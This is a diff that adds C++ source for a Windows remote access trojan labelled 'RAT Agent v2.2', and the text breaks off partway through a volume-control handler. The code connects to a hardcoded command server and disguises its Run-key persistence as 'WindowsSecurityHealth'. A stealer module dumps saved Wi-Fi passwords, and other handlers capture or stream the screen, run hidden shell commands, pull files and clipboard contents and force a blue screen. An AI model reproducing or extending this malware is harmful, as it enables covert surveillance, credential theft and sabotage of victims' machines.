@@ -1,0 +1,1188 @@
+// RAT Agent v2.2 - C++ Port
+// Compile: g++ -std=c++17 -o agent.exe agent.cpp -lws2_32 -lwinhttp -lole32 -loleaut32 -lgdi32 -lgdiplus -lshlwapi -ladvapi32 -lcrypt32 -lbcrypt -lshell32 -luuid
+
+#define WIN32_LEAN_AND_MEAN
+#define _WIN32_WINNT 0x0601
+
+#include <windows.h>
+#include <winhttp.h>
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <shlobj.h>
+#include <shlwapi.h>
+#include <gdiplus.h>
+#include <bcrypt.h>
+#include <wincrypt.h>
+#include <lmcons.h>
+#include <tlhelp32.h>
+#include <psapi.h>
+#include <mmdeviceapi.h>
+#include <endpointvolume.h>
+#include <shellapi.h>
+
+#include <string>
+#include <vector>
+#include <map>
+#include <fstream>
+#include <sstream>
+#include <iostream>
+#include <chrono>
+#include <thread>
+#include <mutex>
+#include <functional>
+#include <regex>
+#include <filesystem>
+#include <random>
+#include <iomanip>
+#include <algorithm>
+
+#pragma comment(lib, "ws2_32.lib")
+#pragma comment(lib, "winhttp.lib")
+#pragma comment(lib, "ole32.lib")
+#pragma comment(lib, "oleaut32.lib")
+#pragma comment(lib, "gdi32.lib")
+#pragma comment(lib, "gdiplus.lib")
+#pragma comment(lib, "shlwapi.lib")
+#pragma comment(lib, "advapi32.lib")
+#pragma comment(lib, "crypt32.lib")
+#pragma comment(lib, "bcrypt.lib")
+#pragma comment(lib, "shell32.lib")
+#pragma comment(lib, "uuid.lib")
+
+namespace fs = std::filesystem;
+
+// ============== Configuration ==============
+const std::string WS_HOST = "26.14.123.41";
+const int WS_PORT = 8765;
+const int RECONNECT_DELAY = 3;
+const std::string PERSISTENCE_NAME = "WindowsSecurityHealth";
+
+std::string APPDATA;
+std::string LOCALAPPDATA;
+std::string PERSISTENCE_FOLDER;
+std::string FFMPEG_FOLDER;
+std::string FFMPEG_PATH;
+const std::string FFMPEG_URL = "https://github.com/BtbN/FFmpeg-Builds/releases/download/latest/ffmpeg-master-latest-win64-gpl.zip";
+
+// Quality presets
+struct StreamQuality { std::string resolution; int fps; std::string bitrate; std::string bufsize; };
+struct RecordQuality { std::string resolution; int fps; int crf; };
+
+std::map<std::string, StreamQuality> STREAM_PRESETS = {
+    {"1080p60", {"1920x1080", 60, "6000k", "12000k"}},
+    {"1080p30", {"1920x1080", 30, "4500k", "9000k"}},
+    {"720p60", {"1280x720", 60, "4000k", "8000k"}},
+    {"720p30", {"1280x720", 30, "2500k", "5000k"}},
+    {"480p", {"854x480", 30, "1500k", "3000k"}}
+};
+
+std::map<std::string, RecordQuality> RECORD_PRESETS = {
+    {"high", {"1920x1080", 30, 20}},
+    {"medium", {"1280x720", 20, 25}},
+    {"low", {"854x480", 15, 30}}
+};
+
+std::string current_stream_quality = "720p30";
+std::string current_record_quality = "medium";
+
+std::map<std::string, std::string> RTMP_SERVERS = {
+    {"youtube", "rtmp://a.rtmp.youtube.com/live2"},
+    {"twitch", "rtmp://live.twitch.tv/app"}
+};
+
+// ============== Utility Functions ==============
+
+void log(const std::string& msg) {
+    auto now = std::chrono::system_clock::now();
+    auto time = std::chrono::system_clock::to_time_t(now);
+    std::tm tm_buf;
+    localtime_s(&tm_buf, &time);
+    std::cout << "[" << std::put_time(&tm_buf, "%H:%M:%S") << "] " << msg << std::endl;
+}
+
+std::string wstring_to_string(const std::wstring& wstr) {
+    if (wstr.empty()) return "";
+    int size = WideCharToMultiByte(CP_UTF8, 0, wstr.c_str(), -1, nullptr, 0, nullptr, nullptr);
+    std::string str(size - 1, 0);
+    WideCharToMultiByte(CP_UTF8, 0, wstr.c_str(), -1, &str[0], size, nullptr, nullptr);
+    return str;
+}
+
+std::wstring string_to_wstring(const std::string& str) {
+    if (str.empty()) return L"";
+    int size = MultiByteToWideChar(CP_UTF8, 0, str.c_str(), -1, nullptr, 0);
+    std::wstring wstr(size - 1, 0);
+    MultiByteToWideChar(CP_UTF8, 0, str.c_str(), -1, &wstr[0], size);
+    return wstr;
+}
+
+std::string base64_encode(const std::vector<unsigned char>& data) {
+    static const char* chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+    std::string result;
+    int val = 0, valb = -6;
+    for (unsigned char c : data) {
+        val = (val << 8) + c;
+        valb += 8;
+        while (valb >= 0) {
+            result.push_back(chars[(val >> valb) & 0x3F]);
+            valb -= 6;
+        }
+    }
+    if (valb > -6) result.push_back(chars[((val << 8) >> (valb + 8)) & 0x3F]);
+    while (result.size() % 4) result.push_back('=');
+    return result;
+}
+
+std::vector<unsigned char> base64_decode(const std::string& encoded) {
+    static const int T[256] = {
+        -1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,
+        -1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,
+        -1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,62,-1,-1,-1,63,
+        52,53,54,55,56,57,58,59,60,61,-1,-1,-1,-1,-1,-1,
+        -1, 0, 1, 2, 3, 4, 5, 6, 7, 8, 9,10,11,12,13,14,
+        15,16,17,18,19,20,21,22,23,24,25,-1,-1,-1,-1,-1,
+        -1,26,27,28,29,30,31,32,33,34,35,36,37,38,39,40,
+        41,42,43,44,45,46,47,48,49,50,51,-1,-1,-1,-1,-1
+    };
+    std::vector<unsigned char> result;
+    int val = 0, valb = -8;
+    for (unsigned char c : encoded) {
+        if (T[c] == -1) break;
+        val = (val << 6) + T[c];
+        valb += 6;
+        if (valb >= 0) {
+            result.push_back((val >> valb) & 0xFF);
+            valb -= 8;
+        }
+    }
+    return result;
+}
+
+std::string generate_uuid() {
+    std::random_device rd;
+    std::mt19937 gen(rd());
+    std::uniform_int_distribution<> dis(0, 15);
+    std::stringstream ss;
+    for (int i = 0; i < 6; i++) ss << std::hex << dis(gen);
+    return ss.str();
+}
+
+std::string get_pc_id() {
+    char hostname[256];
+    gethostname(hostname, sizeof(hostname));
+    DWORD serial;
+    GetVolumeInformationA("C:\\", nullptr, 0, &serial, nullptr, nullptr, nullptr, 0);
+    std::stringstream ss;
+    ss << hostname << "_" << std::hex << std::setfill('0') << std::setw(12) << serial;
+    return ss.str().substr(0, 32);
+}
+
+std::string exec_command(const std::string& cmd) {
+    std::string result;
+    SECURITY_ATTRIBUTES sa = {sizeof(SECURITY_ATTRIBUTES), nullptr, TRUE};
+    HANDLE hRead, hWrite;
+    CreatePipe(&hRead, &hWrite, &sa, 0);
+    SetHandleInformation(hRead, HANDLE_FLAG_INHERIT, 0);
+    
+    STARTUPINFOA si = {sizeof(STARTUPINFOA)};
+    si.dwFlags = STARTF_USESHOWWINDOW | STARTF_USESTDHANDLES;
+    si.wShowWindow = SW_HIDE;
+    si.hStdOutput = hWrite;
+    si.hStdError = hWrite;
+    
+    PROCESS_INFORMATION pi;
+    std::string cmdLine = "cmd.exe /c " + cmd;
+    
+    if (CreateProcessA(nullptr, &cmdLine[0], nullptr, nullptr, TRUE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
+        CloseHandle(hWrite);
+        char buffer[4096];
+        DWORD bytesRead;
+        while (ReadFile(hRead, buffer, sizeof(buffer) - 1, &bytesRead, nullptr) && bytesRead > 0) {
+            buffer[bytesRead] = 0;
+            result += buffer;
+        }
+        WaitForSingleObject(pi.hProcess, 30000);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+    }
+    CloseHandle(hRead);
+    return result;
+}
+
+// ============== Persistence ==============
+
+bool install_persistence() {
+    try {
+        char exePath[MAX_PATH];
+        GetModuleFileNameA(nullptr, exePath, MAX_PATH);
+        
+        fs::create_directories(PERSISTENCE_FOLDER);
+        std::string dest = PERSISTENCE_FOLDER + "\\svc.exe";
+        
+        if (std::string(exePath) != dest) {
+            CopyFileA(exePath, dest.c_str(), FALSE);
+        }
+        
+        HKEY hKey;
+        if (RegOpenKeyExA(HKEY_CURRENT_USER, "Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+            RegSetValueExA(hKey, PERSISTENCE_NAME.c_str(), 0, REG_SZ, (BYTE*)dest.c_str(), dest.length() + 1);
+            RegCloseKey(hKey);
+            log("[+] Persistence installed");
+            return true;
+        }
+    } catch (...) {}
+    return false;
+}
+
+bool remove_persistence() {
+    HKEY hKey;
+    if (RegOpenKeyExA(HKEY_CURRENT_USER, "Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+        RegDeleteValueA(hKey, PERSISTENCE_NAME.c_str());
+        RegCloseKey(hKey);
+    }
+    try { fs::remove_all(PERSISTENCE_FOLDER); } catch (...) {}
+    return true;
+}
+
+// ============== Simple JSON Parser ==============
+
+class JSON {
+public:
+    enum Type { Null, Bool, Number, String, Array, Object };
+    Type type = Null;
+    std::string str_val;
+    double num_val = 0;
+    bool bool_val = false;
+    std::vector<JSON> arr;
+    std::map<std::string, JSON> obj;
+    
+    JSON() = default;
+    JSON(const std::string& s) : type(String), str_val(s) {}
+    JSON(const char* s) : type(String), str_val(s) {}
+    JSON(int n) : type(Number), num_val(n) {}
+    JSON(double n) : type(Number), num_val(n) {}
+    JSON(bool b) : type(Bool), bool_val(b) {}
+    
+    static JSON object() { JSON j; j.type = Object; return j; }
+    static JSON array() { JSON j; j.type = Array; return j; }
+    
+    JSON& operator[](const std::string& key) { type = Object; return obj[key]; }
+    JSON& operator[](size_t idx) { return arr[idx]; }
+    
+    bool has(const std::string& key) const { return obj.find(key) != obj.end(); }
+    std::string get_string(const std::string& key, const std::string& def = "") const {
+        auto it = obj.find(key);
+        return (it != obj.end() && it->second.type == String) ? it->second.str_val : def;
+    }
+    int get_int(const std::string& key, int def = 0) const {
+        auto it = obj.find(key);
+        return (it != obj.end() && it->second.type == Number) ? (int)it->second.num_val : def;
+    }
+    
+    std::string dump() const {
+        std::ostringstream ss;
+        switch (type) {
+            case Null: ss << "null"; break;
+            case Bool: ss << (bool_val ? "true" : "false"); break;
+            case Number: ss << num_val; break;
+            case String: 
+                ss << "\"";
+                for (char c : str_val) {
+                    if (c == '"') ss << "\\\"";
+                    else if (c == '\\') ss << "\\\\";
+                    else if (c == '\n') ss << "\\n";
+                    else if (c == '\r') ss << "\\r";
+                    else if (c == '\t') ss << "\\t";
+                    else ss << c;
+                }
+                ss << "\"";
+                break;
+            case Array:
+                ss << "[";
+                for (size_t i = 0; i < arr.size(); i++) {
+                    if (i > 0) ss << ",";
+                    ss << arr[i].dump();
+                }
+                ss << "]";
+                break;
+            case Object:
+                ss << "{";
+                bool first = true;
+                for (const auto& [k, v] : obj) {
+                    if (!first) ss << ",";
+                    ss << "\"" << k << "\":" << v.dump();
+                    first = false;
+                }
+                ss << "}";
+                break;
+        }
+        return ss.str();
+    }
+    
+    static JSON parse(const std::string& s) {
+        size_t pos = 0;
+        return parse_value(s, pos);
+    }
+    
+private:
+    static void skip_ws(const std::string& s, size_t& pos) {
+        while (pos < s.size() && (s[pos] == ' ' || s[pos] == '\n' || s[pos] == '\r' || s[pos] == '\t')) pos++;
+    }
+    
+    static JSON parse_value(const std::string& s, size_t& pos) {
+        skip_ws(s, pos);
+        if (pos >= s.size()) return JSON();
+        
+        if (s[pos] == '"') return parse_string(s, pos);
+        if (s[pos] == '{') return parse_object(s, pos);
+        if (s[pos] == '[') return parse_array(s, pos);
+        if (s[pos] == 't' || s[pos] == 'f') return parse_bool(s, pos);
+        if (s[pos] == 'n') { pos += 4; return JSON(); }
+        return parse_number(s, pos);
+    }
+    
+    static JSON parse_string(const std::string& s, size_t& pos) {
+        pos++; // skip "
+        std::string result;
+        while (pos < s.size() && s[pos] != '"') {
+            if (s[pos] == '\\' && pos + 1 < s.size()) {
+                pos++;
+                if (s[pos] == 'n') result += '\n';
+                else if (s[pos] == 'r') result += '\r';
+                else if (s[pos] == 't') result += '\t';
+                else result += s[pos];
+            } else {
+                result += s[pos];
+            }
+            pos++;
+        }
+        pos++; // skip "
+        return JSON(result);
+    }
+    
+    static JSON parse_number(const std::string& s, size_t& pos) {
+        size_t start = pos;
+        if (s[pos] == '-') pos++;
+        while (pos < s.size() && (isdigit(s[pos]) || s[pos] == '.')) pos++;
+        return JSON(std::stod(s.substr(start, pos - start)));
+    }
+    
+    static JSON parse_bool(const std::string& s, size_t& pos) {
+        if (s.substr(pos, 4) == "true") { pos += 4; return JSON(true); }
+        pos += 5; return JSON(false);
+    }
+    
+    static JSON parse_object(const std::string& s, size_t& pos) {
+        JSON j = JSON::object();
+        pos++; // skip {
+        skip_ws(s, pos);
+        while (pos < s.size() && s[pos] != '}') {
+            auto key = parse_string(s, pos);
+            skip_ws(s, pos);
+            pos++; // skip :
+            j.obj[key.str_val] = parse_value(s, pos);
+            skip_ws(s, pos);
+            if (s[pos] == ',') pos++;
+            skip_ws(s, pos);
+        }
+        pos++; // skip }
+        return j;
+    }
+    
+    static JSON parse_array(const std::string& s, size_t& pos) {
+        JSON j = JSON::array();
+        pos++; // skip [
+        skip_ws(s, pos);
+        while (pos < s.size() && s[pos] != ']') {
+            j.arr.push_back(parse_value(s, pos));
+            skip_ws(s, pos);
+            if (s[pos] == ',') pos++;
+            skip_ws(s, pos);
+        }
+        pos++; // skip ]
+        return j;
+    }
+};
+
+// ============== FFmpeg Manager ==============
+
+class FFmpegManager {
+public:
+    static bool is_installed() {
+        if (fs::exists(FFMPEG_PATH)) return true;
+        std::string result = exec_command("ffmpeg -version 2>&1");
+        return result.find("ffmpeg version") != std::string::npos;
+    }
+    
+    static std::string get_path() {
+        return fs::exists(FFMPEG_PATH) ? FFMPEG_PATH : "ffmpeg";
+    }
+    
+    static JSON install() {
+        if (is_installed()) {
+            JSON r = JSON::object();
+            r["status"] = "OK";
+            r["path"] = get_path();
+            return r;
+        }
+        JSON r = JSON::object();
+        r["error"] = "Auto-install not implemented in C++ version";
+        return r;
+    }
+    
+    static JSON list_devices() {
+        JSON result = JSON::object();
+        result["video"] = JSON::array();
+        result["audio"] = JSON::array();
+        
+        std::string output = exec_command(get_path() + " -list_devices true -f dshow -i dummy 2>&1");
+        
+        bool in_video = false, in_audio = false;
+        std::istringstream iss(output);
+        std::string line;
+        std::regex device_regex("\"([^\"]+)\"");
+        
+        while (std::getline(iss, line)) {
+            if (line.find("DirectShow video") != std::string::npos) { in_video = true; in_audio = false; }
+            else if (line.find("DirectShow audio") != std::string::npos) { in_video = false; in_audio = true; }
+            else if (line.find("Alternative") == std::string::npos) {
+                std::smatch match;
+                if (std::regex_search(line, match, device_regex)) {
+                    if (in_video) result["video"].arr.push_back(JSON(match[1].str()));
+                    else if (in_audio) result["audio"].arr.push_back(JSON(match[1].str()));
+                }
+            }
+        }
+        return result;
+    }
+};
+
+// ============== Screenshot ==============
+
+std::vector<unsigned char> capture_screenshot() {
+    std::vector<unsigned char> result;
+    
+    Gdiplus::GdiplusStartupInput gdiplusStartupInput;
+    ULONG_PTR gdiplusToken;
+    Gdiplus::GdiplusStartup(&gdiplusToken, &gdiplusStartupInput, nullptr);
+    
+    int width = GetSystemMetrics(SM_CXSCREEN);
+    int height = GetSystemMetrics(SM_CYSCREEN);
+    
+    HDC hdcScreen = GetDC(nullptr);
+    HDC hdcMem = CreateCompatibleDC(hdcScreen);
+    HBITMAP hBitmap = CreateCompatibleBitmap(hdcScreen, width, height);
+    SelectObject(hdcMem, hBitmap);
+    BitBlt(hdcMem, 0, 0, width, height, hdcScreen, 0, 0, SRCCOPY);
+    
+    Gdiplus::Bitmap bitmap(hBitmap, nullptr);
+    
+    CLSID pngClsid;
+    CLSIDFromString(L"{557CF406-1A04-11D3-9A73-0000F81EF32E}", &pngClsid);
+    
+    IStream* stream = nullptr;
+    CreateStreamOnHGlobal(nullptr, TRUE, &stream);
+    bitmap.Save(stream, &pngClsid);
+    
+    STATSTG stat;
+    stream->Stat(&stat, STATFLAG_NONAME);
+    result.resize(stat.cbSize.QuadPart);
+    
+    LARGE_INTEGER li = {0};
+    stream->Seek(li, STREAM_SEEK_SET, nullptr);
+    ULONG bytesRead;
+    stream->Read(result.data(), result.size(), &bytesRead);
+    
+    stream->Release();
+    DeleteObject(hBitmap);
+    DeleteDC(hdcMem);
+    ReleaseDC(nullptr, hdcScreen);
+    Gdiplus::GdiplusShutdown(gdiplusToken);
+    
+    return result;
+}
+
+// ============== Streamer ==============
+
+class RTMPStreamer {
+    HANDLE process = nullptr;
+    
+public:
+    JSON start_screen(const std::string& stream_key, const std::string& platform) {
+        if (!FFmpegManager::is_installed()) {
+            auto r = FFmpegManager::install();
+            if (r.has("error")) return r;
+        }
+        stop();
+        
+        auto q = STREAM_PRESETS[current_stream_quality];
+        std::string rtmp_url = RTMP_SERVERS[platform] + "/" + stream_key;
+        
+        log("[*] Starting screen stream to " + platform);
+        
+        std::string cmd = FFmpegManager::get_path() + 
+            " -f gdigrab -framerate " + std::to_string(q.fps) +
+            " -video_size " + q.resolution + " -i desktop" +
+            " -f lavfi -i anullsrc=channel_layout=stereo:sample_rate=44100" +
+            " -c:v libx264 -preset veryfast -tune zerolatency" +
+            " -b:v " + q.bitrate + " -maxrate " + q.bitrate + " -bufsize " + q.bufsize +
+            " -pix_fmt yuv420p -g " + std::to_string(q.fps * 2) +
+            " -c:a aac -b:a 128k -f flv \"" + rtmp_url + "\"";
+        
+        STARTUPINFOA si = {sizeof(STARTUPINFOA)};
+        si.dwFlags = STARTF_USESHOWWINDOW;
+        si.wShowWindow = SW_HIDE;
+        PROCESS_INFORMATION pi;
+        
+        if (CreateProcessA(nullptr, &cmd[0], nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
+            process = pi.hProcess;
+            CloseHandle(pi.hThread);
+            Sleep(4000);
+            
+            DWORD exitCode;
+            if (GetExitCodeProcess(process, &exitCode) && exitCode != STILL_ACTIVE) {
+                JSON r = JSON::object();
+                r["error"] = "Stream failed to start";
+                return r;
+            }
+            
+            log("[+] Screen stream started!");
+            JSON r = JSON::object();
+            r["status"] = "Streaming";
+            r["platform"] = platform;
+            r["quality"] = current_stream_quality;
+            return r;
+        }
+        
+        JSON r = JSON::object();
+        r["error"] = "Failed to start FFmpeg";
+        return r;
+    }
+    
+    JSON stop() {
+        if (process) {
+            TerminateProcess(process, 0);
+            WaitForSingleObject(process, 3000);
+            CloseHandle(process);
+            process = nullptr;
+            log("[*] Stream stopped");
+        }
+        JSON r = JSON::object();
+        r["status"] = "Stopped";
+        return r;
+    }
+};
+
+// ============== Video Recorder ==============
+
+class VideoRecorder {
+public:
+    JSON record_screen(int duration) {
+        if (!FFmpegManager::is_installed()) {
+            auto r = FFmpegManager::install();
+            if (r.has("error")) return r;
+        }
+        
+        auto q = RECORD_PRESETS[current_record_quality];
+        duration = std::clamp(duration, 1, 120);
+        std::string output = std::string(std::getenv("TEMP")) + "\\scr_" + generate_uuid() + ".mp4";
+        
+        log("[*] Recording screen " + std::to_string(duration) + "s");
+        
+        std::string cmd = FFmpegManager::get_path() + " -y" +
+            " -f gdigrab -framerate " + std::to_string(q.fps) +
+            " -video_size " + q.resolution + " -i desktop" +
+            " -t " + std::to_string(duration) +
+            " -c:v libx264 -preset ultrafast -crf " + std::to_string(q.crf) +
+            " -pix_fmt yuv420p \"" + output + "\"";
+        
+        exec_command(cmd);
+        
+        if (fs::exists(output) && fs::file_size(output) > 1000) {
+            std::ifstream file(output, std::ios::binary);
+            std::vector<unsigned char> data((std::istreambuf_iterator<char>(file)), {});
+            file.close();
+            
+            JSON r = JSON::object();
+            r["data"] = base64_encode(data);
+            r["filename"] = "screen.mp4";
+            r["size"] = (int)data.size();
+            
+            fs::remove(output);
+            log("[+] Screen recorded: " + std::to_string(data.size()) + " bytes");
+            return r;
+        }
+        
+        JSON r = JSON::object();
+        r["error"] = "Recording failed";
+        return r;
+    }
+};
+
+// ============== Stealer ==============
+
+class Stealer {
+    std::string temp_dir;
+    
+public:
+    std::string run() {
+        log("[*] Running stealer...");
+        std::string report = "=== STEALER REPORT ===\n";
+        
+        auto now = std::chrono::system_clock::now();
+        auto time = std::chrono::system_clock::to_time_t(now);
+        std::tm tm_buf;
+        localtime_s(&tm_buf, &time);
+        std::ostringstream oss;
+        oss << std::put_time(&tm_buf, "%Y-%m-%d %H:%M:%S");
+        report += "Time: " + oss.str() + "\n\n";
+        
+        report += steal_wifi();
+        report += steal_sysinfo();
+        
+        log("[+] Stealer done");
+        return report;
+    }
+    
+private:
+    std::string steal_wifi() {
+        std::string result = "=== WIFI ===\n";
+        std::string output = exec_command("netsh wlan show profiles");
+        
+        std::regex profile_regex("All User Profile\\s*:\\s*(.+)");
+        std::smatch match;
+        std::string::const_iterator searchStart(output.cbegin());
+        
+        while (std::regex_search(searchStart, output.cend(), match, profile_regex)) {
+            std::string profile = match[1].str();
+            // Trim
+            profile.erase(0, profile.find_first_not_of(" \t\r\n"));
+            profile.erase(profile.find_last_not_of(" \t\r\n") + 1);
+            
+            std::string pwd_output = exec_command("netsh wlan show profile \"" + profile + "\" key=clear");
+            std::regex key_regex("Key Content\\s*:\\s*(.+)");
+            std::smatch key_match;
+            
+            if (std::regex_search(pwd_output, key_match, key_regex)) {
+                result += profile + ": " + key_match[1].str() + "\n";
+            } else {
+                result += profile + ": N/A\n";
+            }
+            searchStart = match.suffix().first;
+        }
+        return result + "\n";
+    }
+    
+    std::string steal_sysinfo() {
+        char hostname[256], username[UNLEN + 1];
+        DWORD size = UNLEN + 1;
+        gethostname(hostname, sizeof(hostname));
+        GetUserNameA(username, &size);
+        
+        return std::string("=== SYSTEM ===\n") +
+               "PC: " + hostname + "\n" +
+               "User: " + username + "\n";
+    }
+};
+
+// ============== Agent ==============
+
+class Agent {
+    std::string pc_id;
+    std::string cwd;
+    RTMPStreamer streamer;
+    VideoRecorder recorder;
+    Stealer stealer;
+    SOCKET sock = INVALID_SOCKET;
+    
+public:
+    Agent() {
+        pc_id = get_pc_id();
+        cwd = std::string(std::getenv("USERPROFILE"));
+        log("[*] Agent: " + pc_id);
+    }
+    
+    JSON get_info() {
+        JSON info = JSON::object();
+        
+        char hostname[256];
+        gethostname(hostname, sizeof(hostname));
+        info["hostname"] = hostname;
+        
+        char ip[64] = "?";
+        hostent* host = gethostbyname(hostname);
+        if (host) inet_ntop(AF_INET, host->h_addr_list[0], ip, sizeof(ip));
+        info["ip"] = ip;
+        
+        SYSTEM_INFO si;
+        GetSystemInfo(&si);
+        info["cpu_info"] = std::to_string(si.dwNumberOfProcessors) + " cores";
+        
+        MEMORYSTATUSEX mem = {sizeof(MEMORYSTATUSEX)};
+        GlobalMemoryStatusEx(&mem);
+        info["ram_total"] = std::to_string(mem.ullTotalPhys / (1024 * 1024 * 1024)) + " GB";
+        
+        info["os_info"] = "Windows";
+        info["gpu_info"] = "?";
+        
+        return info;
+    }
+    
+    JSON handle(const JSON& data) {
+        std::string cmd = data.get_string("command");
+        JSON params = data.has("params") ? data.obj.at("params") : JSON::object();
+        
+        log("[CMD] " + cmd);
+        
+        // Command handlers
+        if (cmd == "screenshot") return cmd_screenshot(params);
+        if (cmd == "start_screen_stream") return streamer.start_screen(params.get_string("stream_key"), params.get_string("platform", "twitch"));
+        if (cmd == "stop_all") return streamer.stop();
+        if (cmd == "record_screen") return recorder.record_screen(params.get_int("duration", 10));
+        if (cmd == "stealer") { JSON r = JSON::object(); r["data"] = stealer.run(); return r; }
+        if (cmd == "lock") return cmd_lock();
+        if (cmd == "shutdown") return cmd_shutdown();
+        if (cmd == "restart") return cmd_restart();
+        if (cmd == "bsod") return cmd_bsod();
+        if (cmd == "execute_cmd") return cmd_execute(params);
+        if (cmd == "list_dir") return cmd_list_dir();
+        if (cmd == "change_dir") return cmd_change_dir(params);
+        if (cmd == "download_file") return cmd_download_file(params);
+        if (cmd == "processes") return cmd_processes();
+        if (cmd == "clipboard_get") return cmd_clipboard_get();
+        if (cmd == "clipboard_set") return cmd_clipboard_set(params);
+        if (cmd == "show_message") return cmd_show_message(params);
+        if (cmd == "selfdestruct") { remove_persistence(); exit(0); }
+        if (cmd == "uninstall") { JSON r = JSON::object(); r["status"] = remove_persistence() ? "OK" : "Failed"; return r; }
+        if (cmd == "reinstall") { JSON r = JSON::object(); r["status"] = install_persistence() ? "OK" : "Failed"; return r; }
+        if (cmd == "vol_max") return cmd_vol_max();
+        if (cmd == "vol_min") return cmd_vol_min();
+        if (cmd == "full_report") return cmd_full_report();
+        if (cmd == "install_ffmpeg") return FFmpegManager::install();
+        if (cmd == "get_quality") return cmd_get_quality();
+        if (cmd == "set_stream_quality") return cmd_set_stream_quality(params);
+        if (cmd == "set_record_quality") return cmd_set_record_quality(params);
+        
+        JSON r = JSON::object();
+        r["error"] = "Unknown command: " + cmd;
+        return r;
+    }
+    
+private:
+    JSON cmd_screenshot(const JSON&) {
+        auto data = capture_screenshot();
+        if (!data.empty()) {
+            JSON r = JSON::object();
+            r["data"] = base64_encode(data);
+            return r;
+        }
+        JSON r = JSON::object();
+        r["error"] = "Screenshot failed";
+        return r;
+    }
+    
+    JSON cmd_lock() { LockWorkStation(); JSON r = JSON::object(); r["status"] = "Locked"; return r; }
+    JSON cmd_shutdown() { exec_command("shutdown /s /t 0"); JSON r = JSON::object(); r["status"] = "Shutdown"; return r; }
+    JSON cmd_restart() { exec_command("shutdown /r /t 0"); JSON r = JSON::object(); r["status"] = "Restart"; return r; }
+    
+    JSON cmd_bsod() {
+        typedef NTSTATUS(NTAPI* pRtlAdjustPrivilege)(ULONG, BOOLEAN, BOOLEAN, PBOOLEAN);
+        typedef NTSTATUS(NTAPI* pNtRaiseHardError)(NTSTATUS, ULONG, ULONG, PULONG_PTR, ULONG, PULONG);
+        
+        HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+        if (ntdll) {
+            auto RtlAdjustPrivilege = (pRtlAdjustPrivilege)GetProcAddress(ntdll, "RtlAdjustPrivilege");
+            auto NtRaiseHardError = (pNtRaiseHardError)GetProcAddress(ntdll, "NtRaiseHardError");
+            
+            if (RtlAdjustPrivilege && NtRaiseHardError) {
+                BOOLEAN enabled;
+                ULONG response;
+                RtlAdjustPrivilege(19, TRUE, FALSE, &enabled);
+                NtRaiseHardError(0xC0000022, 0, 0, nullptr, 6, &response);
+            }
+        }
+        JSON r = JSON::object();
+        r["status"] = "BSOD";
+        return r;
+    }
+    
+    JSON cmd_execute(const JSON& p) {
+        std::string output = exec_command(p.get_string("cmd"));
+        JSON r = JSON::object();
+        r["output"] = output.empty() ? "OK" : output;
+        return r;
+    }
+    
+    JSON cmd_list_dir() {
+        JSON r = JSON::object();
+        r["path"] = cwd;
+        std::string files;
+        for (const auto& entry : fs::directory_iterator(cwd)) {
+            files += (entry.is_directory() ? "[D] " : "[F] ") + entry.path().filename().string() + "\n";
+        }
+        r["files"] = files;
+        return r;
+    }
+    
+    JSON cmd_change_dir(const JSON& p) {
+        std::string path = p.get_string("path");
+        if (path == "..") cwd = fs::path(cwd).parent_path().string();
+        else if (fs::is_directory(path)) cwd = path;
+        else if (fs::is_directory(cwd + "\\" + path)) cwd = cwd + "\\" + path;
+        else { JSON r = JSON::object(); r["error"] = "Path not found"; return r; }
+        return cmd_list_dir();
+    }
+    
+    JSON cmd_download_file(const JSON& p) {
+        std::string path = p.get_string("path");
+        if (!fs::path(path).is_absolute()) path = cwd + "\\" + path;
+        
+        if (fs::is_regular_file(path)) {
+            std::ifstream file(path, std::ios::binary);
+            std::vector<unsigned char> data((std::istreambuf_iterator<char>(file)), {});
+            JSON r = JSON::object();
+            r["data"] = base64_encode(data);
+            r["filename"] = fs::path(path).filename().string();
+            return r;
+        }
+        JSON r = JSON::object();
+        r["error"] = "Not found";
+        return r;
+    }
+    
+    JSON cmd_processes() {
+        std::string output;
+        HANDLE snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+        if (snapshot != INVALID_HANDLE_VALUE) {
+            PROCESSENTRY32 pe = {sizeof(PROCESSENTRY32)};
+            if (Process32First(snapshot, &pe)) {
+                int count = 0;
+                do {
+                    if (count++ >= 50) break;
+                    output += std::to_string(pe.th32ProcessID) + " | " + pe.szExeFile + "\n";
+                } while (Process32Next(snapshot, &pe));
+            }
+            CloseHandle(snapshot);
+        }
+        JSON r = JSON::object();
+        r["processes"] = output;
+        return r;
+    }
+    
+    JSON cmd_clipboard_get() {
+        JSON r = JSON::object();
+        if (OpenClipboard(nullptr)) {
+            HANDLE h = GetClipboardData(CF_TEXT);
+            if (h) r["text"] = (char*)GlobalLock(h);
+            GlobalUnlock(h);
+            CloseClipboard();
+        } else r["text"] = "";
+        return r;
+    }
+    
+    JSON cmd_clipboard_set(const JSON& p) {
+        std::string text = p.get_string("text");
+        if (OpenClipboard(nullptr)) {
+            EmptyClipboard();
+            HGLOBAL h = GlobalAlloc(GMEM_MOVEABLE, text.size() + 1);
+            memcpy(GlobalLock(h), text.c_str(), text.size() + 1);
+            GlobalUnlock(h);
+            SetClipboardData(CF_TEXT, h);
+            CloseClipboard();
+        }
+        JSON r = JSON::object();
+        r["status"] = "OK";
+        return r;
+    }
+    
+    JSON cmd_show_message(const JSON& p) {
+        std::string text = p.get_string("text");
+        std::string title = p.get_string("title", "Message");
+        std::thread([=]() { MessageBoxA(nullptr, text.c_str(), title.c_str(), MB_OK | MB_ICONINFORMATION); }).detach();
+        JSON r = JSON::object();
+        r["status"] = "OK";
+        return r;
+    }
+    
+    JSON cmd_vol_max() {
+        CoInitialize(nullptr);
+        IMMDeviceEnumerator* enumerator = nullptr;
